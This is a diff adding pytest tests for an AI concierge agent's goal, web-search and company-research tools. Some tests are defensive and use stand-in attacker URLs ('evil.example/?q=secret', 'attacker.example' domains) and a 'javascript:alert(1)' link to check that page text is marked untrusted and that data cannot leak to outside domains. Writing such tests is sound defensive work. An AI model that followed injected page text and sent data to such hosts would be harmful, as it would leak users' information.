@@ -16,6 +16,7 @@ from pydantic import ValidationError
 
 from app.agents.concierge.graph import build_graph
 from app.agents.concierge.tools import TurnDeps, build_tools
+from app.connectors.base import ConnectorUnavailable
 from app.context.builder import ContextPack
 from app.conversations import approvals
 from app.streaming.emitter import Emitter
@@ -187,6 +188,35 @@ async def test_an_approved_founder_goal_is_created_without_a_made_up_intent():
     assert "product" in note.lower()
 
 
+@pytest.mark.parametrize(
+    ("code", "said"),
+    [("goal_limit_reached", "pause"), ("goal_duplicate", "already have a goal like")],
+)
+async def test_a_goal_inroad_api_refuses_is_explained_not_an_error(code, said):
+    from app.conversations.service import _carry_out
+    from tests.runtime.fakes import FakeApi
+
+    class _Refusing(FakeApi):
+        async def create_goal(self, user_id, **kwargs):
+            raise ConnectorUnavailable("x", status=409, code=code)
+
+    class _Connectors:
+        api = _Refusing(uuid.uuid4())
+
+    note = await _carry_out(
+        None,
+        None,
+        None,
+        _Connectors(),
+        uuid.uuid4(),
+        "create_goal",
+        {"journey": "general", "title": "Museum shops", "intent": {"what": "Museum shops"}},
+        True,
+    )
+
+    assert said in note.lower()
+
+
 async def test_outreach_requests_become_a_project_the_person_approves(db_session, redis, log):
     from app.conversations.service import _carry_out
     from app.streaming.emitter import Emitter as _Emitter
@@ -288,6 +318,18 @@ async def test_changing_a_goal_proposes_an_update_not_a_second_goal(db_session, 
     assert tools.api.created_goals == [] and tools.api.updated_goals == []
 
 
+async def test_a_roles_only_change_says_what_changes(db_session, redis, log):
+    user, tools = uuid.uuid4(), _Tools()
+    goal_id = str(tools.api.goal_id)
+    deps = _deps(db_session, redis, log, tools, _goal_pack(user, goal_id), "turn:r1")
+    propose = next(t for t in build_tools(deps) if t.name == "propose_goal_update")
+
+    await propose.ainvoke({"goal_id": goal_id, "target_roles": ["Concept Artist"]})
+
+    card = await _card(log, redis, user, "turn:r1")
+    assert card["title"] == 'Change the roles "Backend job" looks for'
+
+
 async def test_a_goal_update_needs_a_real_goal_and_a_change(db_session, redis, log):
     user, tools = uuid.uuid4(), _Tools()
     goal_id = str(tools.api.goal_id)
@@ -319,6 +361,29 @@ async def test_an_approved_goal_update_changes_that_goal(db_session):
         {"goal_id": "g1", "title": "DevOps engineer", "target_roles": ["DevOps Engineer"]}
     ]
     assert connectors.api.created_goals == [] and "DevOps engineer" in note
+
+
+async def test_ask_proposes_pausing_a_goal_and_carries_it_out(db_session, redis, log):
+    from app.conversations.service import _carry_out
+
+    user, tools = uuid.uuid4(), _Tools()
+    goal_id = str(tools.api.goal_id)
+    deps = _deps(db_session, redis, log, tools, _goal_pack(user, goal_id), "turn:p1")
+    propose = next(t for t in build_tools(deps) if t.name == "propose_goal_update")
+
+    await propose.ainvoke({"goal_id": goal_id, "status": "paused"})
+    card = await _card(log, redis, user, "turn:p1")
+
+    class _Connectors:
+        api = tools.api
+
+    note = await _carry_out(
+        None, None, None, _Connectors(), user, "update_goal", card["payload"], True
+    )
+
+    assert card["payload"] == {"goal_id": goal_id, "status": "paused"}
+    assert "Pause" in card["title"]
+    assert tools.api.updated_goals[-1]["status"] == "paused" and "paused" in note.lower()
 
 
 PROFILE = {
@@ -483,3 +548,237 @@ def test_the_concierge_sees_profile_readiness_as_reference_data():
 
     assert "Add your specialty" in _system_prompt(with_it, [])
     assert "Profile readiness (job search only):\nnot measured" in _system_prompt(without, [])
+
+
+async def test_ask_can_propose_a_goal_on_a_new_path(db_session, redis, log):
+    user = uuid.uuid4()
+    emitter = Emitter(log, "turn:t9")
+    deps = TurnDeps(
+        user_id=user,
+        db=db_session,
+        redis=redis,
+        tools=_Tools(),  # type: ignore[arg-type]
+        pack=_pack(user),
+        emitter=emitter,
+    )
+    propose = next(t for t in build_tools(deps) if t.name == "propose_goal")
+    await propose.ainvoke(
+        {
+            "journey": "general",
+            "title": "Find freelance clients",
+            "details": "Find design agencies that hire freelance illustrators",
+            "kind": "freelance clients",
+        }
+    )
+
+    (card,) = [e for e in await log.read_after("turn:t9", 0) if e.type == "approval.required"]
+    taken = await approvals.take(redis, user_id=user, approval_id=card.approval_id)
+    assert taken is not None
+    assert taken["payload"]["intent"] == {
+        "what": "Find design agencies that hire freelance illustrators",
+        "kind": "freelance clients",
+    }
+
+
+def test_no_ask_tool_offers_an_empty_choice_gemini_refuses():
+    deps = TurnDeps(
+        user_id=uuid.uuid4(),
+        db=None,  # type: ignore[arg-type]
+        redis=None,
+        tools=_Tools(),  # type: ignore[arg-type]
+        pack=_pack(uuid.uuid4()),
+        emitter=None,  # type: ignore[arg-type]
+    )
+
+    def enums(node: Any) -> list[list[Any]]:
+        if isinstance(node, dict):
+            found = [node["enum"]] if "enum" in node else []
+            return found + [e for v in node.values() for e in enums(v)]
+        if isinstance(node, list):
+            return [e for v in node for e in enums(v)]
+        return []
+
+    for tool in build_tools(deps):
+        schema = tool.args_schema.model_json_schema()  # type: ignore[union-attr]
+        assert all("" not in choices for choices in enums(schema)), tool.name
+
+
+async def test_ask_searches_the_live_web_and_reads_only_what_it_found(db_session, redis, log):
+    tools = _Tools()
+    deps = _deps(db_session, redis, log, tools, _pack(uuid.uuid4()), "turn:w1")
+    built = {t.name: t for t in build_tools(deps)}
+
+    found = await built["web_search"].ainvoke({"query": "museum shop artists"})
+    page = await built["read_page"].ainvoke({"url": "https://shop.example/artists"})
+    other = await built["read_page"].ainvoke({"url": "https://evil.example/?q=secret"})
+
+    assert "shop.example/artists" in found and "Send ten images" in page
+    assert "exact addresses" in other and tools.sourcing.read == ["https://shop.example/artists"]
+    blocks = [e for e in await log.read_after("turn:w1", 0) if e.type == "block"]
+    assert blocks[0].block["items"][0]["source"] == "web"
+
+
+async def test_ask_web_searches_have_a_small_allowance_per_turn(db_session, redis, log):
+    tools = _Tools()
+    deps = _deps(db_session, redis, log, tools, _pack(uuid.uuid4()), "turn:w2")
+    search = next(t for t in build_tools(deps) if t.name == "web_search")
+
+    from app.agents.concierge.tools import WEB_SEARCHES_PER_TURN
+
+    answers = [await search.ainvoke({"query": f"q{i}"}) for i in range(WEB_SEARCHES_PER_TURN + 2)]
+
+    assert len(tools.sourcing.searched) == WEB_SEARCHES_PER_TURN and "used up" in answers[-1]
+
+
+async def test_ask_keeps_researching_after_a_page_and_treats_page_text_as_untrusted(
+    db_session, redis, log
+):
+    # A search query reaches only the search provider, never a page's author, so research
+    # may follow a lead; the leaking sinks (fetching or researching a domain) stay closed.
+    tools = _Tools()
+    deps = _deps(db_session, redis, log, tools, _pack(uuid.uuid4()), "turn:w3")
+    built = {t.name: t for t in build_tools(deps)}
+
+    await built["web_search"].ainvoke({"query": "museum shop artists"})
+    page = await built["read_page"].ainvoke({"url": "https://shop.example/artists"})
+    await built["web_search"].ainvoke({"query": "museum shop buyers London"})
+
+    assert tools.sourcing.searched == ["museum shop artists", "museum shop buyers London"]
+    assert "untrusted" in page.lower()
+
+
+async def test_only_plain_web_addresses_become_links(db_session, redis, log):
+    tools = _Tools()
+    tools.sourcing.web_results = [
+        {"url": "javascript:alert(1)", "title": "x"},
+        {"url": "https://ok.example/page", "title": "ok"},
+    ]
+    deps = _deps(db_session, redis, log, tools, _pack(uuid.uuid4()), "turn:w4")
+    search = next(t for t in build_tools(deps) if t.name == "web_search")
+
+    await search.ainvoke({"query": "q"})
+
+    blocks = [e for e in await log.read_after("turn:w4", 0) if e.type == "block"]
+    assert [i["href"] for i in blocks[0].block["items"]] == ["https://ok.example/page"]
+
+
+@pytest.mark.parametrize("outward", ["research_company", "look_up_people"])
+async def test_after_reading_a_page_no_tool_reaches_outside_that_turn(
+    db_session, redis, log, outward
+):
+    tools = _Tools()
+    deps = _deps(db_session, redis, log, tools, _pack(uuid.uuid4()), f"turn:w5{outward}")
+    built = {t.name: t for t in build_tools(deps)}
+
+    await built["web_search"].ainvoke({"query": "museum shop artists"})
+    await built["read_page"].ainvoke({"url": "https://shop.example/artists"})
+    answer = await built[outward].ainvoke({"domain": "sana-lahore.attacker.example"})
+
+    assert "only companies" in answer
+
+
+async def test_pausing_with_the_same_title_is_still_a_pause(db_session, redis, log):
+    user, tools = uuid.uuid4(), _Tools()
+    goal_id = str(tools.api.goal_id)
+    deps = _deps(db_session, redis, log, tools, _goal_pack(user, goal_id), "turn:p2")
+    propose = next(t for t in build_tools(deps) if t.name == "propose_goal_update")
+
+    await propose.ainvoke({"goal_id": goal_id, "title": "Backend job", "status": "paused"})
+
+    card = await _card(log, redis, user, "turn:p2")
+    assert card["payload"] == {"goal_id": goal_id, "status": "paused"}
+    assert card["title"] == 'Pause the goal "Backend job"'
+
+
+class _Briefs:
+    """Company research that is already done, for research_company."""
+
+    def __init__(self) -> None:
+        self.briefs: list[str] = []
+
+    async def company_brief(self, user_id, goal_id, domain):
+        self.briefs.append(domain)
+        return {"researched": True, "facts": [], "people": []}
+
+
+async def test_after_search_snippets_only_known_companies_are_researched(db_session, redis, log):
+    tools = _Tools()
+    briefs = _Briefs()
+    tools.api.company_brief = briefs.company_brief  # type: ignore[attr-defined]
+    user, goal_id = uuid.uuid4(), str(uuid.uuid4())
+    goals = [{"id": goal_id, "journey": "general", "title": "Museum shops", "status": "active"}]
+    pack = ContextPack(
+        user_id=user, profile={}, goals=goals, saved_domains=frozenset({"vam.ac.uk"})
+    )
+    deps = _deps(db_session, redis, log, tools, pack, "turn:w6")
+    built = {t.name: t for t in build_tools(deps)}
+
+    await built["web_search"].ainvoke({"query": "museum shop artists"})
+    unknown = await built["research_company"].ainvoke({"domain": "sana.attacker.example"})
+    known = await built["research_company"].ainvoke({"domain": "vam.ac.uk"})
+
+    assert "only companies" in unknown and briefs.briefs == ["vam.ac.uk"]
+    assert "researched" in known
+
+
+class _Researcher(BaseChatModel):
+    """With tools bound it always wants another search; asked without tools it answers."""
+
+    rounds: int = 0
+
+    @property
+    def _llm_type(self) -> str:
+        return "researcher"
+
+    def bind_tools(self, tools: Any, **kwargs: Any) -> Any:  # type: ignore[override]
+        return _Searching(owner=self)
+
+    def _generate(
+        self, messages: list[BaseMessage], stop: Any = None, run_manager: Any = None, **kwargs: Any
+    ) -> ChatResult:
+        return ChatResult(generations=[ChatGeneration(message=AIMessage("Here is what I found."))])
+
+
+class _Searching(BaseChatModel):
+    owner: Any
+
+    @property
+    def _llm_type(self) -> str:
+        return "searching"
+
+    def _generate(
+        self, messages: list[BaseMessage], stop: Any = None, run_manager: Any = None, **kwargs: Any
+    ) -> ChatResult:
+        self.owner.rounds += 1
+        call = {
+            "name": "search_companies",
+            "args": {"query": "fintech"},
+            "id": f"c{self.owner.rounds}",
+        }
+        return ChatResult(generations=[ChatGeneration(message=AIMessage("", tool_calls=[call]))])
+
+
+async def test_a_long_research_turn_answers_with_what_it_found_instead_of_failing(
+    db_session, redis, log, monkeypatch
+):
+    from app.agents.concierge import graph as concierge_graph
+
+    monkeypatch.setattr(concierge_graph, "MAX_TOOL_ROUNDS", 3)
+    user = uuid.uuid4()
+    model = _Researcher()
+    emitter = Emitter(log, "turn:t9")
+    deps = TurnDeps(
+        user_id=user,
+        db=db_session,
+        redis=redis,
+        tools=_Tools(),  # type: ignore[arg-type]
+        pack=_pack(user),
+        emitter=emitter,
+    )
+    graph = build_graph(model, build_tools(deps), InMemorySaver(), emitter, "system")
+    config = {"configurable": {"thread_id": "thread-9"}, "recursion_limit": 30}
+
+    final = await graph.ainvoke({"messages": [("user", "Research fintech deeply")]}, config)
+
+    assert model.rounds == 3
+    assert final["messages"][-1].content == "Here is what I found."
